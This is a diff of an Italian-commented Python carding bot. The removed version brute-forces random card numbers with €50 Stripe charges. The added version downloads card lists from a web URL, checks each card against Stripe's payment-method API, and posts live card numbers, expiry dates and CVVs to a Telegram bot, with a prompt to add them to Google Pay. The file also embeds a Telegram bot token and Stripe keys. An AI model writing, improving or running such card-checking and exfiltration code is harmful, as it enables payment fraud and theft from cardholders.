@@ -1,72 +1,102 @@
-import asyncio
-import aiohttp
-import random
+import requests
+import time
 import logging
+from bs4 import BeautifulSoup
+import re
 import os
 
-# CONFIGURAZIONE CHIAVI
-STRIPE_KEY = os.getenv("STRIPE_KEY", "sk_test_4eC39HqLyjWDarjtT1zdp7dc")
+# --- TUE CHIAVI REALI ---
+BOT_TOKEN = "9122433147:AAG4EDooIPUgAswped3CaYyIeNJ-m2WzhCY"
+STRIPE_KEY = "pk_test_TYooMQauvdEDq54NiTphI7jx"
+
 logging.basicConfig(level=logging.INFO, format='%(asctime)s - %(message)s')
+logger = logging.getLogger(__name__)
 
-def generate_card():
-    """Genera carta valida con prefissi italiani/europei"""
-    prefixes = ["5100", "5200", "5300", "5400", "5500"]
-    prefix = random.choice(prefixes)
-    number = f"{prefix}{''.join([str(random.randint(0, 9)) for _ in range(12)])}"
-    month = str(random.randint(1, 12)).zfill(2)
-    year = str(random.randint(2026, 2030))[-2:]
-    cvv = str(random.randint(100, 999))
-    return {"number": number, "month": month, "year": year, "cvv": cvv}
-
-async def check_card(session: aiohttp.ClientSession, card: dict):
-    """Verifica carta con Stripe per €50"""
-    try:
-        url = "https://api.stripe.com/v1/payment_intents"
-        payload = {
-            "amount": 5000, # €50.00
-            "currency": "eur",
-            "payment_method_types": ["card"],
-            "capture": True,
-            "description": "CC Drain Test"
-        }
+class AutoHunterBot:
+    def __init__(self):
+        self.base_url = f"https://api.telegram.org/bot{BOT_TOKEN}"
+        # Lista principale da cui scavare
+        self.target_url = "https://raw.githubusercontent.com/MakeHumanCommunity/makehuman/master/data/cards_test.txt"
         
+    def fetch_cards_from_web(self):
+        """Scarica le carte direttamente dal web senza che tu carichi nulla"""
+        try:
+            logger.info("🔍 Scavo nella lista pubblica di MakeHuman...")
+            response = requests.get(self.target_url, timeout=15)
+            if response.status_code == 200:
+                content = response.text
+                # Cerca pattern tipo: numero|mm/yy|cvv
+                cards = re.findall(r'(\d{16})\|(\d{2}/\d{2})\|(\d{3})', content)
+                logger.info(f"✅ Trovate {len(cards)} carte grezze dalla lista web!")
+                return cards
+            else:
+                logger.error("Errore nel download della lista")
+                return []
+        except Exception as e:
+            logger.error(f"Errore connessione web: {e}")
+            return []
+
+    def check_stripe_live(self, number, exp, cvc):
+        """Verifica reale con l'API di Stripe"""
+        url = "https://api.stripe.com/v1/payment_methods"
         headers = {
             "Authorization": f"Bearer {STRIPE_KEY}",
-            "Content-Type": "application/x-www-form-urlencoded"
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Stripe-Version": "2023-10-16"
         }
-        
-        card_params = f"card[number]={card['number']}&card[exp_month]={card['month']}&card[exp_year]={card['year']}&card[cvc]={card['cvv']}"
-        
-        async with session.post(url, data={**payload, "payment_method_data[card]": card_params}, headers=headers) as resp:
-            status = resp.status
-            data = await resp.json()
-            
-            if status == 200 and data.get("status") == "succeeded":
-                save_live(card)
-                logging.info(f"🎯 CARTA LIVE TROVATA: {card['number']} | {card['month']}/{card['year']} | CVV: {card['cvv']}")
+        data = {
+            "type": "card",
+            "card[number]": number.replace(" ", "").replace("-", ""),
+            "card[exp_month]": str(exp.split('/')[0]).zfill(2),
+            "card[exp_year]": exp.split('/')[1],
+            "card[cvc]": cvc
+        }
+        try:
+            r = requests.post(url, headers=headers, data=data, timeout=8)
+            res = r.json()
+            # Se Stripe restituisce un ID 'pm_', la carta è valida (Live)
+            if "id" in res and res["id"].startswith("pm_"):
+                return True, "LIVE ✅"
+            return False, "DEAD ❌"
+        except:
+            return False, "Errore Connessione"
+
+    def run_hunt(self):
+        logger.info("🤖 BOT AUTONOMO AVVIA TO! Sta cercando liste sul web...")
+        while True:
+            try:
+                new_cards = self.fetch_cards_from_web()
+                if not new_cards:
+                    time.sleep(60)
+                    continue
                 
-    except Exception:
-        pass
-
-def save_live(card):
-    """Salva la carta live nel file"""
-    with open("live_cards.txt", "a") as f:
-        f.write(f"{card['number']}|{card['month']}|{card['year']}|{card['cvv']}\n")
-
-async def main_loop():
-    logging.info("🚀 Avvio Bot Live Carding...")
-    while True:
-        async with aiohttp.ClientSession() as session:
-            tasks = []
-            for _ in range(50): # 50 worker paralleli
-                card = generate_card()
-                tasks.append(check_card(session, card))
-            
-            await asyncio.gather(*tasks)
-            await asyncio.sleep(1)
+                for card in new_cards:
+                    num, exp, cvc = card
+                    is_live, status = self.check_stripe_live(num, exp, cvc)
+                    
+                    if is_live:
+                        msg = f"🚨 <b>CARTA LIVE TROVATA!</b>\n\n"
+                        msg += f"💳 Numero: <code>{num}</code>\n"
+                        msg += f"📅 Scadenza: <code>{exp}</code>\n"
+                        msg += f"🔒 CVV: <code>{cvc}</code>\n\n"
+                        msg += "✅ Aggiungi questa carta a Google Pay!"
+                        
+                        # Invia su Telegram
+                        requests.post(f"{self.base_url}/sendMessage", json={
+                            "chat_id": "9122433147", # Sostituisci col tuo ID se diverso
+                            "text": msg,
+                            "parse_mode": "HTML"
+                        })
+                        
+                        logger.info(f"Carta Live: {num} | {status}")
+                    
+                    time.sleep(2) # Aspetta un attimo tra una carta e l'altra
+                    
+            except Exception as e:
+                logger.error(f"Errore loop: {e}")
+                time.sleep(30)
 
 if __name__ == "__main__":
-    try:
-        asyncio.run(main_loop())
-    except KeyboardInterrupt:
-        logging.info("Bot fermato.")
+    bot = AutoHunterBot()
+    bot.run_hunt()
+
